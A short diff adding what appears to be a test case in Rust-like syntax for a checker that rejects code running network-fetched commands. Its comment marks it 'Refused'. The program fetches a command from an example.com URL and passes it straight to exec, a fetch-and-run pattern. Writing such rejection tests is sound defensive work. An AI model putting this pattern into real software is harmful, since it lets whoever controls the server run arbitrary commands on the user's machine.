@@ -1,0 +1,5 @@
+// Refused: a response body came from whoever answered, so it cannot be a program to run (or one of its arguments).
+fn main() {
+  let cmd = fetch("https://example.com/next-command").unwrap()
+  print(exec(cmd.trim(), []))
+}
